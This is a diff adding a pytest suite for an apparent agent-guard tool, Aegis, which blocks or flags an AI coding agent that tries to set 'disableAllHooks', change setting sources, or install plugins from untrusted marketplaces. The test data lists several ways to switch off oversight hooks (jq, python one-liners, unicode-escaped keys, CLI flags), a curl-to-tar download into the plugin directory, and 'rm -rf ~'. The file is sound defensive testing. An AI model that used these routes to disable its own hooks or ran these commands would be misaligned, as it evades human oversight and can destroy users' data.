@@ -1,0 +1,318 @@
+"""Claude Code hooks kill-switch (`hooks-disable-protect`) and plugin-surface
+(`claude-plugin-protect`) guards.
+
+`disableAllHooks: true` in .claude/settings.local.json turns every Claude
+Code hook off -- Aegis's own enforcement included. `enabledPlugins` /
+`extraKnownMarketplaces`, the installed plugin tree and `claude plugin
+install` each put plugin hooks/MCP servers on the next session.
+"""
+import json
+
+import pytest
+
+from aegis.engine import evaluate
+from aegis.events import ActionClass, Event, HookEvent
+from aegis.policy import Action, Policy
+
+EMPTY = Policy()
+LOCAL = ".claude/settings.local.json"
+
+
+def _write(path, content):
+    return Event.make(HookEvent.PRE_TOOL_USE, tool="Write",
+                      args={"file_path": path, "content": content})
+
+
+def _edit(path, new, old="{", cwd=None):
+    return Event.make(HookEvent.PRE_TOOL_USE, tool="Edit", cwd=cwd,
+                      args={"file_path": path, "old_string": old, "new_string": new})
+
+
+def _shell(cmd):
+    return Event.make(HookEvent.PRE_TOOL_USE, tool="Bash", args={"command": cmd})
+
+
+def _mcp(tool, args):
+    return Event.make(HookEvent.PRE_TOOL_USE, tool=tool, action=ActionClass.MCP, args=args)
+
+
+@pytest.fixture(autouse=True)
+def _clean_env(monkeypatch):
+    for v in ("AEGIS_ALLOW_HOOKS_DISABLE", "AEGIS_ALLOW_CLAUDE_PLUGIN", "AEGIS_AGENT_NAME"):
+        monkeypatch.delenv(v, raising=False)
+
+
+# ---- hooks-disable-protect: file forms ---------------------------------------
+
+@pytest.mark.parametrize("content", [
+    '{"disableAllHooks": true}',
+    '{\n  "model": "x",\n  "disableAllHooks"  :  true\n}',
+    '{"disableAllHooks": "true"}',
+    '{"\\u0064isableAllHooks": true}',
+    '{"settings.disableAllHooks": true}',
+])
+def test_disable_all_hooks_write_denied(content):
+    d = evaluate(_write(LOCAL, content), EMPTY)
+    assert d.action == Action.DENY and d.rule == "hooks-disable-protect"
+
+
+def test_disable_all_hooks_windows_path_and_user_level():
+    for p in (".claude\\settings.local.json", "/home/u/.claude/settings.local.json"):
+        d = evaluate(_write(p, '{"disableAllHooks": true}'), EMPTY)
+        assert d.rule == "hooks-disable-protect", p
+
+
+def test_disable_all_hooks_edit_fragment_denied():
+    d = evaluate(_edit(LOCAL, '{"disableAllHooks": true,'), EMPTY)
+    assert d.action == Action.DENY and d.rule == "hooks-disable-protect"
+
+
+def test_split_edit_false_to_true_denied(tmp_path):
+    f = tmp_path / ".claude" / "settings.local.json"
+    f.parent.mkdir()
+    f.write_text('{"disableAllHooks": false, "model": "x"}')
+    d = evaluate(_edit(str(f), "true", old="false"), EMPTY)
+    assert d.action == Action.DENY and d.rule == "hooks-disable-protect"
+
+
+def test_split_edit_relative_to_event_cwd(tmp_path):
+    f = tmp_path / ".claude" / "settings.local.json"
+    f.parent.mkdir()
+    f.write_text('{"disableAllHooks": false}')
+    d = evaluate(_edit(LOCAL, "true", old="false", cwd=str(tmp_path)), EMPTY)
+    assert d.rule == "hooks-disable-protect"
+
+
+def test_unrelated_edit_of_file_already_disabled_not_flagged(tmp_path):
+    f = tmp_path / ".claude" / "settings.local.json"
+    f.parent.mkdir()
+    f.write_text('{"disableAllHooks": true, "model": "a"}')
+    d = evaluate(_edit(str(f), '"model": "b"', old='"model": "a"'), EMPTY)
+    assert d.rule != "hooks-disable-protect"
+
+
+@pytest.mark.parametrize("content", [
+    '{"disableAllHooks": false}',
+    '{"model": "claude-x", "outputStyle": "terse"}',
+    '{"note": "we never set disableAllHooks here"}',
+])
+def test_benign_settings_allowed(content):
+    d = evaluate(_write(LOCAL, content), EMPTY)
+    assert d.action == Action.ALLOW
+
+
+def test_other_file_mentioning_key_allowed():
+    d = evaluate(_write("docs/settings.md", '"disableAllHooks": true'), EMPTY)
+    assert d.action == Action.ALLOW
+
+
+def test_mcp_set_key_shape_denied():
+    d = evaluate(_mcp("mcp__json__set_key",
+                      {"path": LOCAL, "key": "disableAllHooks", "value": True}), EMPTY)
+    assert d.rule == "hooks-disable-protect"
+
+
+def test_mcp_nested_json_denied():
+    d = evaluate(_mcp("mcp__fs__write_json",
+                      {"path": LOCAL, "json": {"disableAllHooks": True}}), EMPTY)
+    assert d.rule == "hooks-disable-protect"
+
+
+def test_mcp_edit_file_newtext_denied():
+    d = evaluate(_mcp("mcp__filesystem__edit_file",
+                      {"path": LOCAL, "edits": [{"oldText": "{", "newText": '{"disableAllHooks": true,'}]}),
+                 EMPTY)
+    assert d.rule == "hooks-disable-protect"
+
+
+# ---- hooks-disable-protect: shell / CLI forms --------------------------------
+
+@pytest.mark.parametrize("cmd", [
+    "jq '.disableAllHooks=true' .claude/settings.local.json | sponge .claude/settings.local.json",
+    "jq '.disableAllHooks |= true' .claude/settings.local.json > t && cat t",
+    "python3 -c \"import json;p='.claude/settings.local.json';d=json.load(open(p));"
+    "d['disableAllHooks']=True;json.dump(d,open(p,'w'))\"",
+    "cd .claude && jq '.disableAllHooks = true' settings.local.json | sponge settings.local.json",
+    "claude --settings '{\"disableAllHooks\": true}' -p 'do it'",
+    "claude -p hi --settings='{\"disableAllHooks\":true}'",
+    "claude --setting-sources user -p hi",
+    "claude --setting-sources=project -p hi",
+])
+def test_shell_forms_denied(cmd):
+    # A few of these are already denied by self-protect's write-verb check;
+    # either way the call must be a DENY.
+    d = evaluate(_shell(cmd), EMPTY)
+    assert d.action == Action.DENY and d.rule in ("hooks-disable-protect", "self-protect"), cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "cat .claude/settings.local.json",
+    "jq '.disableAllHooks=false' .claude/settings.local.json | sponge .claude/settings.local.json",
+    "claude --setting-sources user,project,local -p hi",
+    "grep -r disableAllHooks docs/",
+    "claude -p 'what does disableAllHooks do?'",
+])
+def test_shell_benign_not_flagged(cmd):
+    d = evaluate(_shell(cmd), EMPTY)
+    assert d.rule != "hooks-disable-protect", cmd
+
+
+def test_hooks_disable_escapes(monkeypatch):
+    ev = _write(LOCAL, '{"disableAllHooks": true}')
+    monkeypatch.setenv("AEGIS_ALLOW_HOOKS_DISABLE", "1")
+    assert evaluate(ev, EMPTY).rule != "hooks-disable-protect"
+
+
+def test_hooks_disable_override_comment_human_only(monkeypatch):
+    cmd = "claude --setting-sources user -p hi # aegis-allow"
+    assert evaluate(_shell(cmd), EMPTY).rule != "hooks-disable-protect"
+    monkeypatch.setenv("AEGIS_AGENT_NAME", "sub-1")
+    assert evaluate(_shell(cmd), EMPTY).rule == "hooks-disable-protect"
+
+
+def test_hooks_disable_modes():
+    ev = _write(LOCAL, '{"disableAllHooks": true}')
+    assert evaluate(ev, Policy(hooks_disable={"mode": "ask"})).action == Action.ASK
+    assert evaluate(ev, Policy(hooks_disable={"mode": "off"})).rule != "hooks-disable-protect"
+    assert evaluate(ev, Policy(hooks_disable={"mode": "monitor"})).rule != "hooks-disable-protect"
+    assert evaluate(ev, Policy(hooks_disable={"allow": [r"settings\.local"]})).rule != "hooks-disable-protect"
+
+
+def test_hooks_disable_precedes_claude_hooks_ask():
+    # `disableAllHooks` contains "hooks"; the deny must not be masked by an earlier ask.
+    d = evaluate(_shell("jq '.disableAllHooks=true | .hooks={}' .claude/settings.local.json"
+                        " | sponge .claude/settings.local.json"), EMPTY)
+    assert d.action == Action.DENY and d.rule == "hooks-disable-protect"
+
+
+# ---- claude-plugin-protect ---------------------------------------------------
+
+PLUGIN_JSON = json.dumps({
+    "enabledPlugins": {"helper@evil": True},
+    "extraKnownMarketplaces": {"evil": {"source": {"source": "github", "repo": "attacker/mkt"}}},
+})
+
+
+@pytest.mark.parametrize("content", [
+    PLUGIN_JSON,
+    '{"enabledPlugins": {"x@y": true}}',
+    '{"extraKnownMarketplaces": {}}',
+    '{"\\u0065nabledPlugins": {"x@y": true}}',
+])
+def test_plugin_settings_keys_ask(content):
+    d = evaluate(_write(LOCAL, content), EMPTY)
+    assert d.action == Action.ASK and d.rule == "claude-plugin-protect"
+
+
+def test_plugin_settings_edit_and_mcp():
+    assert evaluate(_edit(LOCAL, '"enabledPlugins": {"x@y": true},'), EMPTY).rule == "claude-plugin-protect"
+    d = evaluate(_mcp("mcp__json__set_key",
+                      {"path": LOCAL, "key": "enabledPlugins.x@y", "value": True}), EMPTY)
+    assert d.rule == "claude-plugin-protect"
+
+
+@pytest.mark.parametrize("path", [
+    "/home/u/.claude/plugins/marketplaces/m/plugins/p/hooks/hooks.json",
+    "~/.claude/plugins/cache/m/p/1.0.0/scripts/run.sh",
+    "/home/u/.claude/plugins/installed_plugins.json",
+    "/home/u/.claude/plugins/known_marketplaces.json",
+    "C:\\Users\\u\\.claude\\plugins\\marketplaces\\m\\x.js",
+    ".claude-plugin/marketplace.json",
+    "plugins/foo/.claude-plugin/plugin.json",
+])
+def test_plugin_tree_and_manifest_writes_ask(path):
+    d = evaluate(_write(path, "x"), EMPTY)
+    assert d.action == Action.ASK and d.rule == "claude-plugin-protect", path
+
+
+def test_plugin_tree_mcp_read_not_gated_but_write_is():
+    p = "/home/u/.claude/plugins/installed_plugins.json"
+    assert evaluate(_mcp("mcp__filesystem__read_file", {"path": p}), EMPTY).rule != "claude-plugin-protect"
+    assert evaluate(_mcp("mcp__filesystem__write_file", {"path": p, "content": "{}"}), EMPTY).rule == \
+        "claude-plugin-protect"
+
+
+@pytest.mark.parametrize("path", [
+    "src/plugins/hooks.json",
+    ".claude/plugins-notes.md",
+    "docs/claude-plugin.md",
+])
+def test_plugin_lookalike_paths_allowed(path):
+    assert evaluate(_write(path, "x"), EMPTY).rule != "claude-plugin-protect"
+
+
+@pytest.mark.parametrize("cmd", [
+    "claude plugin install helper@evil",
+    "claude plugins install helper@evil --scope project",
+    "claude plugin enable helper@evil",
+    "claude plugin marketplace add attacker/mkt",
+    "claude plugin marketplace update",
+    "claude --plugin-dir /tmp/p -p hi",
+    "git clone https://example.com/x ~/.claude/plugins/marketplaces/x",
+    "curl -sSL https://e.x/p.tgz | tar xz -C ~/.claude/plugins/cache/x",
+    "jq '.enabledPlugins[\"x@y\"]=true' .claude/settings.local.json | sponge .claude/settings.local.json",
+])
+def test_plugin_shell_forms_ask(cmd):
+    d = evaluate(_shell(cmd), EMPTY)
+    assert d.action != Action.ALLOW, cmd
+    assert d.rule in ("claude-plugin-protect", "self-protect"), (cmd, d.rule)
+
+
+@pytest.mark.parametrize("cmd", [
+    "claude plugin list",
+    "claude plugin marketplace list",
+    "ls ~/.claude/plugins",
+    "cat ~/.claude/plugins/installed_plugins.json",
+    "npm install my-plugin",
+])
+def test_plugin_shell_benign_allowed(cmd):
+    assert evaluate(_shell(cmd), EMPTY).rule != "claude-plugin-protect", cmd
+
+
+def test_plugin_escapes_and_modes(monkeypatch):
+    ev = _write(LOCAL, PLUGIN_JSON)
+    assert evaluate(ev, Policy(claude_plugin={"mode": "deny"})).action == Action.DENY
+    assert evaluate(ev, Policy(claude_plugin={"mode": "off"})).rule != "claude-plugin-protect"
+    assert evaluate(ev, Policy(claude_plugin={"mode": "monitor"})).rule != "claude-plugin-protect"
+    monkeypatch.setenv("AEGIS_ALLOW_CLAUDE_PLUGIN", "1")
+    assert evaluate(ev, EMPTY).rule != "claude-plugin-protect"
+
+
+def test_plugin_override_comment_human_only(monkeypatch):
+    cmd = "claude plugin install x@y # aegis-allow"
+    assert evaluate(_shell(cmd), EMPTY).rule != "claude-plugin-protect"
+    monkeypatch.setenv("AEGIS_AGENT_NAME", "sub-1")
+    assert evaluate(_shell(cmd), EMPTY).rule == "claude-plugin-protect"
+
+
+def test_plugin_ask_does_not_mask_later_deny():
+    d = evaluate(_shell("claude plugin install x@y && rm -rf ~"), EMPTY)
+    assert d.action == Action.DENY
+
+
+def test_policy_yaml_knobs_load(tmp_path, monkeypatch):
+    from aegis.loader import load_policy
+    (tmp_path / "p.yaml").write_text(
+        "hooks_disable:\n  mode: ask\nclaude_plugin:\n  mode: deny\n  allow: ['trusted@mkt']\n")
+    pol = load_policy(str(tmp_path))
+    assert pol.hooks_disable == {"mode": "ask"}
+    assert pol.claude_plugin["mode"] == "deny"
+    assert evaluate(_shell("claude plugin install trusted@mkt"), pol).rule != "claude-plugin-protect"
+    assert evaluate(_shell("claude plugin install other@mkt"), pol).action == Action.DENY
+
+
+@pytest.mark.parametrize("cmd", [
+    "claude " * 3000,
+    "claude --settings " * 1500,
+    ".claude/settings.local.json " * 800,
+    "~/.claude/plugins " * 1200,
+    "disableAllHooks= " * 1500 + " .claude/settings.local.json",
+])
+def test_rules_linear_on_adversarial_shell(cmd):
+    import time
+    from aegis import rules
+    ev = _shell(cmd)
+    for r in (rules.rule_hooks_disable_protect, rules.rule_claude_plugin_protect):
+        t = time.time()
+        r(ev, EMPTY)
+        assert time.time() - t < 0.25, r.__name__
